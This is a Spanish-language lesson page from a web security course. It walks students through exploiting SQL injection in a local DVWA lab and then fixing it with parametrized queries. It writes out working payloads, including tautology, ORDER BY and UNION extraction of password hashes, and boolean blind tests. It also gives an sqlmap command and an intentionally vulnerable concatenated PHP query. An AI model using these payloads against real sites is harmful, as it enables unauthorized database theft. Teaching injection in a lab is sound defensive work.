@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Proyecto 3 · Explotación de inyecciones en laboratorio - Curso Completo de Seguridad Web</title>
+<link rel="stylesheet" href="../../../assets/css/style.css">
+</head>
+<body class="lesson-page">
+<header class="lesson-topbar">
+  <span class="course-name">Curso Completo de Seguridad Web</span>
+  <span class="lesson-tag">Proyectos para tu portafolio</span>
+</header>
+<main class="lesson-content">
+<h1>Proyecto 3 · Explotación de inyecciones en laboratorio</h1>
+<p class="lead">La inyección SQL sigue siendo el rey de la lista OWASP: una consulta que no separa datos de código puede entregar la base entera. En este proyecto vas a explotar SQLi en DVWA en sus tres niveles, entender la diferencia entre inyección clásica, UNION y ciega, y después corregir el mismo código con consultas parametrizadas para mostrar la cara defensiva.</p>
+
+<blockquote>
+Al terminar este proyecto vas a tener un recorrido completo de SQL Injection reproducible: explotación en el nivel bajo de DVWA, extracción con UNION, inyección ciega con sqlmap en el laboratorio local, y la versión segura del mismo formulario con consultas parametrizadas. Además, un cuaderno de bitácora que documenta payload y resultado de cada prueba.
+</blockquote>
+
+<h2>Objetivo del proyecto</h2>
+<p>Vas a <strong>explotar de forma controlada la inyección SQL de DVWA</strong> en tu laboratorio Docker, subiendo de nivel de dificultad, y después vas a escribir la contramedida. El objetivo no es solo "lograr un payload": es entender por qué funciona cada uno y poder explicarlo con la estructura de una consulta SQL. Todo el trabajo se hace en el laboratorio local, nunca contra un sitio real.</p>
+
+<h2>Qué demuestra este proyecto</h2>
+<ul>
+<li>Que entendés cómo se construye una consulta vulnerable por concatenación.</li>
+<li>Que sabés usar UNION para extraer datos de tablas que no ves.</li>
+<li>Que detectás inyección ciega y la explotás con herramientas de forma controlada.</li>
+<li>Que conocés la mitigación real: consultas parametrizadas.</li>
+<li>Que documentás payload, evidencia y remediación de cada prueba.</li>
+</ul>
+<p>En el recorrido vas a tocar los cuatro tipos de inyección que distinguen los reportes reales. La tabla te sirve para ubicar cada nivel de DVWA dentro de su categoría:</p>
+<table>
+<thead>
+<tr><th>Tipo</th><th>Cómo se manifiesta</th><th>Nivel de DVWA que lo practica</th></tr>
+</thead>
+<tbody>
+<tr><td>En banda (error-based)</td><td>El resultado o el error se ven en la página</td><td>Nivel bajo</td></tr>
+<tr><td>UNION-based</td><td>Se agregan filas a la consulta original</td><td>Nivel bajo/medio</td></tr>
+<tr><td>Booleana ciega</td><td>La página cambia solo si la condición es verdadera</td><td>Nivel ciego</td></tr>
+<tr><td>Temporal (time-based)</td><td>La respuesta tarda distinto según la condición</td><td>Nivel ciego con SLEEP()</td></tr>
+</tbody>
+</table>
+
+<h2>Qué necesitás</h2>
+<p>DVWA levantado en Docker (como en el Proyecto 1), acceso al código de <code>dvwa</code>, y sqlmap instalado en Python (<code>pip install sqlmap</code>). El formulario objetivo es la sección SQL Injection del menú de DVWA, donde hay un campo de texto que busca un user ID en la base.</p>
+
+<h2>Pasos del proyecto</h2>
+<h3>1. Entender la consulta vulnerable</h3>
+<p>Antes de cualquier payload, leé el código PHP del laboratorio. La versión vulnerable arma la consulta concatenando la entrada del usuario:</p>
+<pre><code>// dvwa/vulnerabilities/sqli/source/low.php (version vulnerable)
+$id = $_GET['id'];
+$query  = "SELECT first_name, last_name FROM users WHERE user_id = '$id';";</code></pre>
+<p>La comilla del usuario cierra la comilla del código y convierte la consulta en otra cosa. Si en el campo de texto escribís <code>1</code>, la consulta queda intacta. Si escribís <code>1' OR '1'='1</code>, la consulta se vuelve:</p>
+<pre><code>SELECT first_name, last_name FROM users 
+WHERE user_id = '1' OR '1'='1';</code></pre>
+<p>Esa condición es siempre verdadera y devuelve todos los usuarios. Aprender a leer el SQL generado por cada payload es la habilidad que te lleva de copiar ejemplos a razonar inyecciones.</p>
+<div class="callout warn">
+<strong class="tag">Cuidado</strong>
+Las comillas y caracteres se escapan en HTML cuando documentás payloads. En tu bitácora escribí <code>' OR '1'='1</code> y en el navegador pegá el texto tal cual, sin caracteres especiales formateados. Si una comilla se convierte en el carácter de cierre tipográfico, la inyección no funciona y vas a pensar que falló cuando en realidad se rompió al copiar.
+</div>
+
+<h3>2. Inyección clásica en el nivel bajo</h3>
+<p>Con DVWA en el nivel de seguridad bajo, usá la URL directa para ver el efecto de la inyección con el navegador:</p>
+<pre><code>http://localhost:8080/vulnerabilities/sqli/?id=1&amp;Submit=Submit
+http://localhost:8080/vulnerabilities/sqli/?id=1'&amp;Submit=Submit
+http://localhost:8080/vulnerabilities/sqli/?id=1' OR '1'='1&amp;Submit=Submit</code></pre>
+<p>La segunda petición (con la comilla sola) debe devolver un error de SQL, que es la confirmación de que la entrada llega cruda a la consulta. La tercera devuelve todos los usuarios: es la prueba de concepto clásica. Anotá en tu bitácora cada URL con su resultado.</p>
+
+<h3>3. Inyección UNION para extraer datos</h3>
+<p>La inyección UNION permite agregar una segunda consulta a la original para traer datos de otras tablas. El truco es que la cantidad de columnas tiene que coincidir. Primero descubrís cuántas columnas devuelve la consulta original:</p>
+<pre><code>id=1' ORDER BY 1-- -
+id=1' ORDER BY 2-- -
+id=1' ORDER BY 3-- -</code></pre>
+<p>Cuando <code>ORDER BY N</code> devuelve error, la consulta tiene N-1 columnas. Después de saberlás, probás la UNION:</p>
+<pre><code>id=1' UNION SELECT user_id, password FROM users-- -</code></pre>
+<table>
+<thead>
+<tr><th>Payload</th><th>Qué hace</th><th>Qué esperás ver</th></tr>
+</thead>
+<tbody>
+<tr><td><code>1' ORDER BY 2-- -</code></td><td>Prueba cuántas columnas hay</td><td>Resultado normal</td></tr>
+<tr><td><code>1' ORDER BY 3-- -</code></td><td>Prueba una columna más</td><td>Error de SQL</td></tr>
+<tr><td><code>1' UNION SELECT user_id, password FROM users-- -</code></td><td>Une la consulta con la tabla users</td><td>Usuarios y hashes</td></tr>
+<tr><td><code>1' UNION SELECT user_id, user()-- -</code></td><td>Extrae el usuario de la base</td><td>El usuario de la BD</td></tr>
+</tbody>
+</table>
+<p>El hash de password que ves en la tabla es un MD5 en la versión vulnerable de DVWA: documentalo como hallazgo aparte (contraseñas sin hashing moderno), porque esa es exactamente la clase de hallazgo que se reporta con severidad alta.</p>
+
+<h3>4. Inyección ciega</h3>
+<p>Cuando no hay mensajes de error visibles, la inyección es ciega: la página siempre responde igual, salvo que un condicional sea verdadero. Probá en el nivel ciego de DVWA y observá cómo cambia la respuesta:</p>
+<pre><code>id=1' AND '1'='1    - la pagina responde normalmente
+id=1' AND '1'='2    - la pagina no devuelve datos</code></pre>
+<p>Con esa diferencia podés hacer preguntas de sí/no, una letra a la vez, pero a mano es tedioso. En el laboratorio local, y con control absoluto, sqlmap automatiza la extracción. Se usa con la URL de DVWA y su cookie de sesión:</p>
+<pre><code>pip install sqlmap
+python -m sqlmap -u "http://localhost:8080/vulnerabilities/sqli_blind/?id=1&amp;Submit=Submit" \
+  --cookie="PHPSESSID=tu_sesion_de_DVWA" \
+  --batch --dbms=mysql --level=3 --risk=2</code></pre>
+<div class="callout danger">
+<strong class="tag">Alerta</strong>
+sqlmap es una herramienta de explotación de máximo poder: corre cientos de peticiones por segundo, y usarla contra un sitio sin autorización es un delito y además tumbaría el servidor por el ruido. En este proyecto se ejecuta ÚNICAMENTE contra DVWA en tu Docker local, con <code>--batch</code> (sin preguntas interactivas) y con el alcance escrito del Proyecto 1. Si el laboratorio responde lento, bajá el nivel de ruido; nunca apuntes la herramienta a otro objetivo.
+</div>
+
+<h3>5. La versión segura: consultas parametrizadas</h3>
+<p>La contramedida definitiva separa datos de código. Con PDO en PHP, el valor del usuario va como parámetro, nunca concatenado:</p>
+<pre><code>// dvwa/vulnerabilities/sqli/source/impossible.php (version segura)
+$stmt = $pdo-&gt;prepare("SELECT first_name, last_name 
+    FROM users WHERE user_id = :id");
+$stmt-&gt;execute(['id' =&gt; $id]);</code></pre>
+<p>Probá el mismo payload <code>1' OR '1'='1</code> en el nivel "impossible" de DVWA: ya no devuelve todos los usuarios, porque la base trata el valor como dato literal. La misma idea se aplica en Python con los placeholders de <code>?` de sqlite3 o de los ORMs como SQLAlchemy:</p>
+<pre><code># Python: version segura con parametros
+cursor.execute(
+  "SELECT first_name FROM users WHERE user_id = ?",
+  (id_usuario,),
+)</code></pre>
+<p>Reproducí la comparación en tu reporte: el mismo input, la consulta vulnerable y la parametrizada, y el resultado distinto de cada una.</p>
+
+<h3>6. Bitácora de pruebas y hallazgo</h3>
+<p>Escribí la bitácora con cada prueba y su resultado, y cerrá con el hallazgo formal:</p>
+<pre><code>## Hallazgo - SQL Injection (Critica)
+Ubicacion: /vulnerabilities/sqli/?id=1
+Evidencia: payload ' OR '1'='1 devuelve todos los usuarios.
+             UNION SELECT user_id, password FROM users extrae hashes.
+Impacto: lectura y potencialmente escritura de toda la base.
+Remediacion: consultas parametrizadas (PDO) en todas las consultas
+             con entrada de usuario; minimo privilegio en la cuenta de BD.</code></pre>
+
+<h2>Mini ejercicio</h2>
+<ol>
+<li>En el nivel bajo, probá <code>1' OR '1'='1</code> y explicá con tus palabras qué consulta SQL terminó corriendo.</li>
+<li>Con UNION extraé el usuario de la base con <code>user()</code> y anotá el resultado.</li>
+<li>En el nivel ciego, compará las respuestas de <code>AND '1'='1</code> y <code>AND '1'='2</code>.</li>
+<li>Corré sqlmap solo contra el laboratorio y registrá qué bases, tablas y columnas descubrió.</li>
+<li>Probá el payload en el nivel impossible y escribí la diferencia observada.</li>
+</ol>
+
+<h2>Cómo se hace en un trabajo real</h2>
+<ul>
+<li><strong>La explotación se hace con autorización y alcance</strong>: en un pentest el alcance lista exactamente qué parámetros se prueban y qué técnicas se permiten. La inyección se demuestra, se extrae lo mínimo como evidencia y se detiene.</li>
+<li><strong>El hallazgo se reporta con el payload que funciona</strong>: el desarrollador necesita poder reproducir el bug. El reporte incluye el request completo (URL, headers, cuerpo), no solo una frase del resultado.</li>
+<li><strong>Se distingue entre demostrar y extraer todo</strong>: para probar SQLi alcanza con romper la consulta o traer una fila. Vaciar la base completa "porque se puede" no es profesional: es innecesario y fuera de alcance.</li>
+<li><strong>Se recomienda la mitigación en el mismo reporte</strong>: parametrizar consultas, aplicar el mínimo privilegio en la base y validar entrada son las recomendaciones estándar que viajan con cada hallazgo de inyección.</li>
+</ul>
+
+<h2>Verificación</h2>
+<ul>
+<li>El payload <code>' OR '1'='1</code> devuelve todos los usuarios en el nivel bajo y ya no en el nivel impossible.</li>
+<li>La bitácora tiene URL, payload y resultado de al menos cinco pruebas distintas.</li>
+<li>sqlmap corrió únicamente contra <code>127.0.0.1</code> con <code>--batch</code> y con la cookie de la sesión de DVWA.</li>
+<li>El reporte del hallazgo de SQLi tiene severidad, evidencia, impacto y remediación.</li>
+<li>Podés explicar en voz alta por qué las consultas parametrizadas bloquean el payload.</li>
+</ul>
+
+<h2>Qué entregar</h2>
+<ul>
+<li>La bitácora de pruebas con payloads y resultados, organizada por nivel (bajo, medio, impossible).</li>
+<li>El hallazgo de SQL Injection documentado en tu reporte general.</li>
+<li>La versión segura del mismo formulario con PDO o parámetros, como código de ejemplo.</li>
+<li>Captura de la evidencia de sqlmap y de la extracción con UNION.</li>
+<li>El link del repo en tu portafolio.</li>
+</ul>
+
+<p class="lesson-end">Ya explotaste y corregiste la inyección más famosa. El siguiente frente es el del navegador: XSS y CSRF, que es el Proyecto 4.</p>
+</main>
+<footer class="lesson-nav">
+  <a id="prevLesson" class="nav-link prev">← Anterior</a>
+  <button id="markDone" class="btn-done">Marcar como completada</button>
+  <a id="nextLesson" class="nav-link next">Siguiente →</a>
+</footer>
+<script src="../../../assets/js/lesson.js"></script>
+</body>
+</html>
